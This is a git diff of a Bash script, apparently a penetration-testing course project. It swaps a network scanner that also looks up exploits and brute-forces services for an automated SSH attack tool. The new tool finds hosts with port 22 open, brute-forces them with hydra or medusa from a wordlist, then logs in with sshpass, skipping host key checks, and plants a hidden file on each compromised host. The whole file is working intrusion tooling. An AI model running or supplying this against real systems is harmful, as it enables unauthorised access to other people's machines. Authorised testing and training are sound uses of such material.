@@ -1,348 +1,309 @@
 #!/bin/bash
 
-#The script will first check if the user is root and has "admin privaledges"
-root_check(){
-    if [[ ! $(id -u) == "0" ]];
-        then
-            echo "The tool must run as root."
-            exit 1
-    fi
-}
+#The script will first check if the user is root "admin privaledge"
+if [[ $(id -u) != "0" ]];
+	then
+		echo "The script must run with root account"
+		exit 1
+fi
+
+#the script will open an audit folder and will take timestamps for file creations
+mkdir audit 2> /dev/null
+ts=$(date +'%H-%M-%d')
+AF="./audit/$ts.audit_file.txt"
+SAF="./audit/$ts.scan_audit_file.txt"
+BAF="./audit/$ts.bf_audit_file.txt"
+EF="./audit/$ts.audit_error_file.txt"
+touch $AF
+
+ssh_hosts=()
+successful_hosts=()
 
 #the script will check if the required tools for the script are installed
-tools_check(){
-    command -v nmap &> /dev/null
+function nmap_check(){
+	
+	command -v nmap &> /dev/null
 	if [[ $? = "0" ]];
 		then
-			echo "nmap is installed" >> "$or/report.txt"
+			echo "nmap is installed" >> $AF
 		else
-			echo "nmap is not installed, Now installing nmap..." >> "$or/report.txt"
-			(apt update ; apt install nmap -y) &> /dev/null
-	fi
-    command -v hydra &> /dev/null
-	if [[ $? = "0" ]];
-		then
-			echo "hydra is installed" >> "$or/report.txt"
-		else
-			echo "hydra is not installed, Now installing hydra..." >> "$or/report.txt"
-			(apt update ; apt install hydra -y) &> /dev/null
-	fi
-    command -v searchsploit &> /dev/null
-	if [[ $? = "0" ]];
-		then
-			echo "searchsploit is installed" >> "$or/report.txt"
-		else
-			echo "searchsploit is not installed, Now installing searchsploit..." >> "$or/report.txt"
-			(apt update ; apt install searchsploit -y) &> /dev/null
+			echo "nmap is not installed, Now installing nmap..." >> $EF
+			apt update ; apt install nmap -y 2>> $EF 1> /dev/null
 	fi
 }
 
-hello(){
-    figlet "Welcome!"
+function sshpass_check(){
+		sshpass_path=$(which sshpass)
+	if [[ -z $sshpass_path ]];
+		then
+			echo "sshpass is not installed, Now installing sshpass..." >> $EF
+			apt update && apt install sshpass -y 2>> $EF 1> /dev/null
+		else
+			echo "sshpass is installed" >> $AF
+	fi
 }
 
-#The script will create a report folder + timestamp of the start of the script
-reporting(){
-ts=$(date "+%H:%M")
-ts2=$(date "+%I:%M %p")
-start_time=$(date +%s)
-
-read -p "Enter a name for the output directory [default is 'vulner']:" ud
-if [[ -z $ud ]];
-    then
-        ud="vulner"
-fi
-
-mkdir -p ./$ud/{logs_$ts,reports_$ts} 2> /dev/null
-echo "The tool will save output logs and reports at: $(pwd)/$ud"
-or="$(pwd)/$ud/reports_$ts"
-ol="$(pwd)/$ud/logs_$ts"
-echo "The tool has started at: $ts2" >> "$or/report.txt"
+function figlet_check(){
+		command -v figlet &> /dev/null
+		if [[ $? = "0" ]];
+			then
+				echo "figlet is installed" >> $AF
+			else
+				echo "figlet is not installed, Now installing figlet..." >> $EF
+				apt update && apt install figlet -y 2>> $EF 1> /dev/null
+		fi
 }
 
-#The script will ask the user to input a network IP address and make sure that its valid
-valid_IP(){
-    read -p "Please enter your target network IP address [ip/netmask-10.0.0.0/24]: " un
-    ip="$(echo $un | cut -d "/" -f 1)"
-    netmask="$(echo $un | cut -d "/" -f 2)"
-
-    if [[ ! $ip =~ ^([0-9]{1,3}\.){3}[0-9]{1,3}$ ]];
-        then
-            echo "your ip address is invalid"
-            echo "Please try again"
-            sleep 2
-            valid_IP
-    fi
-
-    if [[ ! $netmask -lt 32 ]];
-        then
-            echo "Your netmask is invalid"
-            echo "Please try again"
-            sleep 2
-            valid_IP
-        else
-            echo "Your target ip address to scan is: $ip in the network mask: $netmask" | tee -a "$or/report.txt"
-    fi
-    read -p "Please approve the network address to scan [y/n/exit]" ua
-    
-    if [[ $ua == "y" ]];
-        then
-            :
-    elif [[ $ua == "n" ]];
-        then
-            echo "Start again and input the correct network ip address and netmask"
-            sleep 2
-            valid_IP
-    elif [[ $ua == "exit" ]];
-        then
-            echo "The tool will exit in 3 seconds"
-            for x in {1..3};do
-                echo "$x..."
-                sleep 1
-            done
-            exit 1
-    fi
+function medusa_check(){
+		command -v medusa &> /dev/null
+		if [[ $? = "0" ]];
+			then
+				echo "medusa is installed" >> $AF
+			else
+				echo "medusa is not installed, Now installing medusa..." >> $EF
+				apt update && apt install medusa -y 2>> $EF 1> /dev/null
+		fi
 }
 
-#The script will scan the network using the basic/full option
-scanning(){
-    echo "--------------------------------------------------"
-    read -p "The tool has 2 scanning options: basic/full
-    [basic] will scan your network to find TCP and UDP open ports with service version detection
-    [full] will scan like basic but will add vulnerabilities detected on live hosts
-    [+] Please choose your scanning option [basic/full]: " user_scan
-    echo "The user chose scanning mode $user_scan" | tee -a "$or/report.txt"
-
-    case $user_scan in
-        "basic")
-                echo "The tool will start the basic scan on the target: $un"
-                #nmap -Pn -sV -p 21,22,23,3389 --exclude $ip,192.168.202.128 -T5 --open $un -oN "$ol/nmap_scan.txt" &> /dev/null
-                nmap -Pn -sV -p- -sU -sT --exclude $ip,192.168.202.128 --open $un -oN "$ol/nmap_scan.txt" &> /dev/null
-                awk '/Nmap scan report for/ {ip=$5} /Host is up/ {print "\n[" ++i "] Host: " ip} /^[0-9]+\/tcp[[:space:]]+open/ {print "    - Port: " $1 " (" $3 ")"}' "$ol/nmap_scan.txt" >> "$or/hosts.txt"
-                echo "The targets with open ports:" >> "$or/report.txt"
-                awk '/Nmap scan report for/ {ip=$5} /Host is up/ {print "\n[" ++i "] Host: " ip} /^[0-9]+\/tcp[[:space:]]+open/ {print "    - Port: " $1 " (" $3 ")"}' "$ol/nmap_scan.txt" >>"$or/report.txt"
-
-        ;;
-        "full")
-                echo "The tool will start the full scan on the target: $un"
-                #nmap -Pn -sV -p 21,22,23,3389 --script=vuln --exclude $ip,192.168.202.128 -T5 --open $un -oN "$ol/nmap_scan.txt" &> /dev/null
-                nmap -Pn -sV -p- -sU -sT --script=vuln --exclude $ip,192.168.202.128 --open $un -oN "$ol/nmap_scan.txt" &> /dev/null
-                awk '/Nmap scan report for/ {ip=$5} /Host is up/ {print "\n[" ++i "] Host: " ip} /^[0-9]+\/tcp[[:space:]]+open/ {print "    - Port: " $1 " (" $3 ")"}' "$ol/nmap_scan.txt" >> "$or/hosts.txt"
-                echo "The targets with open ports:" >> "$or/report.txt"
-                awk '/Nmap scan report for/ {ip=$5} /Host is up/ {print "\n[" ++i "] Host: " ip} /^[0-9]+\/tcp[[:space:]]+open/ {print "    - Port: " $1 " (" $3 ")"}' "$ol/nmap_scan.txt" >>"$or/report.txt"
-        ;;
-        *)
-                echo "no input or valid scan option has been chosen"
-                scanning
-        ;;
-    esac
+function hydra_check(){
+		command -v hydra &> /dev/null
+		if [[ $? = "0" ]];
+			then
+				echo "hydra is installed" >> $AF
+			else
+				echo "hydra is not installed, Now installing hydra..." >> $EF
+				apt update && apt install hydra -y 2>> $EF 1> /dev/null
+		fi
 }
 
-#The tool will check for vulnerabilities if the user has chosen full scan
-vulnerabilities(){
-if [[ $user_scan = "full" ]];
-    then
-        echo "--------------------------------------------------"
-        echo "The tool will attempt to find exploits for found vulnerabilities..."
-        cve=$(grep -oP 'CVE-\K[0-9]{4}-[0-9]+' "$ol/nmap_scan.txt" | sort -u)
-        for c in $cve ; do
-            searchsploit --cve $c --exclude="/shellcodes/" 
-        done | grep -vE "No Results|Exploit Title|---" | tee -a "$ol/exploits.txt"
-        echo "--------------------------------------------------"
-        echo "[+] The tool has found a total of $(wc -l < $ol/exploits.txt) exploits!"
+function welcome(){
+figlet "Welcome!"
+echo "--------------------------------------------------"
+}
 
+function user_input1(){
+#The script will collect target ip address from the user and validate the address
+echo "The tool will scan the network/host to find running ssh services on your target.
+[*] Please Enter an IP address for a network or a single target [net 192.168.80.0/24 or host 192.168.80.1]:"
+read tip
+
+if [[ $tip =~ ^([0-9]{1,3}\.){3}[0-9]{1,3}(/[0-9]{1,2})?$ ]];
+	then
+		echo "your target IP/subnet is $tip" >> $AF
+	else
+		echo "your input is incorrect, please enter a valid ip address."
+		echo "--------------------------------------------------"	
+		echo "the user has entered incorrect input, please enter a valid ip address" >> $EF 
+		user_input1
 fi
 }
-
-#The script will ask the user to select the host+service to brute force
-service_bf(){
+function network_scanning (){
+# The script will use 'Nmap' to scan the user's input IP address/subnet
+		echo "The script will start to scan your target, please wait..
+		results will be at the file in the path $SAF"
 echo "--------------------------------------------------"
-echo "The tool has found $(grep Host "$or/hosts.txt" | wc -l) active hosts" >> "$or/report.txt"
-echo "The tool has found the following hosts:"
-cat "$or/hosts.txt"
-echo "--------------------------------------------------"
-read -p "Please select which host would you like to brute force:" host_select
-chosen_host=$(awk -v num="[$host_select]" '$1 == num {print $3}' "$or/hosts.txt")
 
-if [[ -n "$chosen_host" ]];
-    then
-        echo "The user selected the host: $chosen_host" >> "$or/report.txt"
-        echo -e "\nThe tool has found the following services:"
-        echo "--------------------------------------------------"
-        awk -v num="[$host_select]" '$1 == num {capture=1; next} /^\[/ {capture=0} capture {print}' "$or/hosts.txt" | grep -oP '\(\K[^)]+' | sed 's/^/[+] /'
-        echo "--------------------------------------------------"
-        read -p "Which service would you like to brute force? [Enter a single service]:" user_service
-
-        if [[ "$user_service" == "ms-wbt-server" ]];
-            then
-                user_service="rdp"
-        fi
-
-        echo "The user selected the service: $user_service for brute force" >> "$or/report.txt"
-        read -p "Your target service is: $user_service, please approve [y/n]:" ua2
-        
-        if [[ $ua2 == "y" ]];
-            then
-                :
-        elif [[ $ua2 == "n" ]];
-            then
-                echo "Please select your service again.."
-                sleep 2
-                service_bf
-        else
-            echo "Your input is invalid, please try again..."
-            sleep 2
-            service_bf
-        fi
-    else
-        echo "Your input is invalid, please try again..."
-        sleep 2
-        service_bf
-fi
+	
+		nmap -PA 22 -p 22 -sV -O --open "$tip" -oG "$SAF" > /dev/null 2>&1
+		while read line
+		do
+			if echo "$line" | grep -q "22/open/tcp"
+				then
+					host=$(echo "$line" | awk '{print $2}')
+					ssh_hosts+=("$host")
+			fi
+		done < "$SAF"
+		echo "SSH hosts found:"
+		echo "SSH hosts found:" >> $AF
+		
+		for host in "${ssh_hosts[@]}"
+			do
+				echo "$host"
+				echo "$host" >> $AF
+		done
+		
+		if [[ ${#ssh_hosts[@]} = 0 ]]
+			then
+				echo "No SSH hosts were found."
+				echo "No SSH hosts were found." >> $EF
+				exit 1
+		fi
+		echo "--------------------------------------------------"
 }
-
-#The script will ask the user either to supply their own user/password list or use a built-in list
-userlist(){
-echo "--------------------------------------------------"
-echo "The tool would like to start Brute forcing your target.
-[+] Please enter your USERS file or press ENTER for built-in credentials:"
+function user_input2 (){
+#The script will ask you enter your users file path. if you do not enter, the script will use the built in credentials file
+echo "The tool has found an open SSH port on your target/s and would like to start Brute forcing your target/s.
+[*] Please enter your USERS file full directory or press 'ENTER' for built-in credentials:"
 read users_file
 
 if [[ -z "$users_file" ]];
 	then
 		users_file="/usr/share/wordlists/fasttrack.txt"
-		echo "No file submitted. The tool will use the built-in list" | tee -a "$or/report.txt"
+		echo "No file submitted. The tool will use the built-in users credentials file which is located at: $users_file"
+		echo "No file submitted. The tool will use the built-in users credentials file which is located at: $users_file" >> $AF
 		echo "--------------------------------------------------"
 	elif
 		[[ ! -f "$users_file" ]];
 	then	
-		echo "The path you entered was not found. Please type in a valid path"
-		userlist
+		echo "The path you entered was not found. Please type in a valid path to your users file: "
+		echo "The path the user has entered for the users file was not found." >> $EF
+		echo "--------------------------------------------------"
+		user_input2
 	else
-		echo "Great! The tool will use your custom user credentials file" | tee -a "$or/report.txt"
+		echo "Your file was submitted successfully! The tool will use your custom user credentials file which is located at: $users_file"
+		echo "The users file was submitted successfully, The tool will use the users custom user credentials file which is located at: $users_file" >> $AF
 		echo "--------------------------------------------------"
 fi
 }
-passlist(){
-echo "[+] Please enter your PASSWORDS file or press ENTER for built-in credentials:"
+function user_input3 (){
+#The script will ask you enter your passwords file path. if you do not enter, the script will use the built in credentials file
+echo "[*] Please enter your PASSWORDS file full directory or press ENTER for built-in credentials:"
 read passwords_file
 
 if [[ -z "$passwords_file" ]];
 	then
 		passwords_file="/usr/share/wordlists/fasttrack.txt"
-		echo "No file submitted. The tool will use the built-in passwords credentials file" | tee -a "$or/report.txt"
+		echo "No file submitted. The tool will use the built-in passwords credentials file which is located at: $passwords_file"
+		echo "No file submitted. The tool will use the built-in passwords credentials file which is located at: $passwords_file" >> $AF
 		echo "--------------------------------------------------"
 	elif
 		[[ ! -f "$passwords_file" ]];
 	then	
-		echo "The path you entered was not found. Please type in a valid path"
+		echo "The path you entered was not found. Please type in a valid path to your passwords file: "
+		echo "The path for the passwords file the user has entered was not found." >> $EF
 		echo "--------------------------------------------------"
-		passlist
+		user_input3
 	else
-		echo "Great! The tool will use your custom password credentials file" | tee -a "$or/report.txt"
+		echo "Your file was submitted successfully! The tool will use your custom password credentials file which is located at: $passwords_file"
+		echo "The users file was submitted successfully, The tool will use the users custom password credentials file which is located at: $passwords_file" >> $AF
 		echo "--------------------------------------------------"
 fi
 }
+function bf_method(){
+#The script will now ask the user if he wants to use hydra or medusa for brute forcing the target
+read -p "The tool will start to Brute force your target.
+[*] Please select which tool you prefer for the brute force attack: [1/2] 
+1 = medusa | 2 = hydra: " bf_user_input
 
-#The script will brute force the target using hydra
-brute_force(){
-echo "The tool will start to brute force your target, please wait.."
-hydra -L $users_file -P $passwords_file $user_service://$chosen_host > $ol/hydra_scan.txt 2> /dev/null
-if ! grep -q "0 valid password found" $ol/hydra_scan.txt;
-    then
-        echo "--------------------------------------------------"
-        echo "SUCCESS! The tool has successfully brute forced your target." | tee -a "$or/report.txt"
-        match=$(grep -B 1 -i "password found" $ol/hydra_scan.txt)
-        userfound=$(echo "$match" | awk -F 'login: ' '{print $2}' | awk '{print $1}')
-        passfound=$(echo "$match" | awk -F 'password: ' '{print $2}' | awk '{print $1}')
-        echo -e "\n[+] Username: $userfound" | tee -a "$or/report.txt"
-        echo "[+] Password: $passfound" | tee -a "$or/report.txt"
-        echo "--------------------------------------------------"
-        read -p "Would you like to brute force another host? [y/n]" ua3
-        if [[ $ua3 = "y" ]];
-            then
-                echo "Ok..."
-                sleep 1
-                service_bf
-                userlist
-                passlist
-                brute_force
-            else
-                :
-        fi
-    else
-        echo "--------------------------------------------------"
-        echo "Sadly, The tool was not able to brute force your target." | tee -a "$or/report.txt"
-        read -p "Would you like to brute force a different service/host? [y/n]" ua3
-        if [[ $ua3 = "y" ]];
-            then
-                echo "Ok..."
-                sleep 1
-                service_bf
-                userlist
-                passlist
-                brute_force
-            else
-                :
-        fi
+if [[ "$bf_user_input" = 1 ]];
+	then
+		echo "The tool will use medusa to brute force." >> $AF
+		medusa_bf
+	
+	elif [[ "$bf_user_input" = 2 ]];
+		then
+			echo "The tool will use hydra to brute force." >> $AF
+			hydra_bf
+	else
+		echo "your input is incorrect, please enter a valid brute force input."
+		echo "your input is incorrect, please enter a valid brute force input." >> $EF
+		bf_method
 fi
 }
 
-search_results(){
-    echo "--------------------------------------------------"
-    read -p "Would you like to search inside the report logs? [y/n]: " ua5
-    if [[ "$ua5" == "y" ]]; then
-        read -p "Enter keyword to search for (like cve,ssh,open...): " keyword
-        echo "Searching results for $keyword..."
-        grep -rni -- "$keyword" "$or" "$ol"
-    fi
+function medusa_bf(){
+#The script will now attempt to brute force your target using medusa
+echo "The tool will start to Brute force your target, please wait..
+		results will be at the file in the path $BAF"
+	medusa -h $host -U $users_file -P $passwords_file -M ssh -f -R 10 >> "$BAF" 2>&1
+	userfound=$(grep -i "ACCOUNT FOUND" "$BAF" | awk -F 'User: ' '{print $2}' | awk '{print $1}')
+	passfound=$(grep -i "ACCOUNT FOUND" "$BAF" | awk -F 'Password: ' '{print $2}' | awk '{print $1}')
+	if grep -q -i "ACCOUNT FOUND" "$BAF";
+		then
+			grep -i "ACCOUNT FOUND" "$BAF" 
+			echo "SUCCESS! medusa has successfully brute forced your target."
+			echo "SUCCESS! medusa has successfully brute forced your target." >> $AF
+		else
+			echo "--------------------------------------------------"
+			echo "The tool was not able to brute force your target using the credentials list." >> $EF
+			echo "The tool was not able to brute force your target using the credentials list."
+			echo "--------------------------------------------------"
+fi
 }
 
-#The script will ask the user if he wants to save all the results into a zip file
-function zip_results(){
-    echo "--------------------------------------------------"
-    read -p "Would you like to save all of the results into a zip file? [y/n]" ua4
-    if [[ $ua4 = "y" ]];
-            then
-                echo "Finalizing and zipping full results..."
-                zip -q -r "./$ud/results.zip" "$ud/logs_$ts" "$ud/reports_$ts"
-                echo "DONE :)"
-            else
-                :
-    fi
+function hydra_bf(){
+#The script will now attempt to brute force your target using hydra
+echo "The tool will start to Brute force your target, please wait..
+		results will be at the file in the path $BAF"
+	hydra -L $users_file -P $passwords_file ssh://$host >> "$BAF" 2>&1
+	grep -B 1 -i "password found" "$BAF" | awk '{print $0}'
+	
+	userfound=$(grep -B 1 -i "password found" "$BAF" | awk -F 'login: ' '{print $2}' | awk '{print $1}')
+	passfound=$(grep -B 1 -i "password found" "$BAF" | awk -F 'password: ' '{print $2}' | awk '{print $1}')
+	if grep -q -i "password found" "$BAF";
+		then
+			echo "SUCCESS! hydra has successfully brute forced your target."
+			echo "SUCCESS! hydra has successfully brute forced your target." >> $AF
+		else
+			echo "The tool was not able to brute force the target using the submitted credentials list." >> $EF
+			echo "The tool was not able to brute force your target using the credentials list."
+			echo "--------------------------------------------------"
+fi
 }
 
-#The script will display final results
-final_results(){
-    echo "--------------------------------------------------"
-    echo "Final Summary:"
-    echo -e "\nDiscovered hosts and open ports:"
-    cat "$or/hosts.txt"
-    echo "--------------------------------------------------"
-    echo "Found Usernames: ${userfound:-None}"
-    echo "Found Passwords: ${passfound:-None}"
-    echo "--------------------------------------------------"
-    echo "All results are saved at: $(pwd)/$ud"
+#The script will check if the brute force found a user, if not, it will continute to the next target (if there is)
+function ensure_credentials(){
+	if [[ -z "$userfound" ]];
+		then
+			echo "No credentials found, exiting."
+			echo "No credentials found, exiting." >> $EF
+			return 1
+	fi
 }
 
-script_duration(){
-end_time=$(date +%s)
-duration=$((end_time - start_time))
-echo -e "[+] The tool ran successfully and took $duration seconds."
+#The script will now run a predefined command 'whoami' and will create a file to test that the connection is valid
+function ssh_command(){
+	echo "--------------------------------------------------"
+	echo "The tool will create a new hidden file on your target as a proof of concept that the script ran successfully."
+	sshpass -p "$passfound" ssh -o StrictHostKeyChecking=no "$userfound"@"$host" '
+	echo "[*] Your target user: $(whoami)"
+	echo "[*] Creating hidden file (.hidden.txt)..."
+	echo "My script has ran successfully :)" > .hidden.txt
+	echo "[*] Reading the hidden file...:"
+	cat .hidden.txt
+	echo "--------------------------------------------------"
+	' 2>/dev/null
+	
+	if [[ $? = 0 ]];
+		then
+			successful_hosts+=("$host")
+			echo "The Target IP: $host has been successfully accessed." >> "$AF"
+	fi
 }
 
-root_check
-hello
-reporting
-tools_check
-valid_IP
-scanning
-vulnerabilities
-service_bf
-userlist
-passlist
-brute_force
-search_results
-zip_results
-final_results
-script_duration
+nmap_check
+sshpass_check
+figlet_check
+medusa_check
+hydra_check
+welcome
+user_input1
+network_scanning
+user_input2
+user_input3
+
+for host in "${ssh_hosts[@]}"
+do
+	userfound=""
+	passfound=""
+	echo "--------------------------------------------------"
+	echo "Now processing host: $host"
+
+bf_method
+
+if ensure_credentials
+	then
+		ssh_command
+fi
+done
+if [[ ${#successful_hosts[@]} = 0 ]];
+	then
+		echo "No hosts were successfully accessed."
+	else
+		echo "Successfully accessed hosts:"
+
+    for host in "${successful_hosts[@]}"
+		do
+			echo "$host"
+    done
+fi
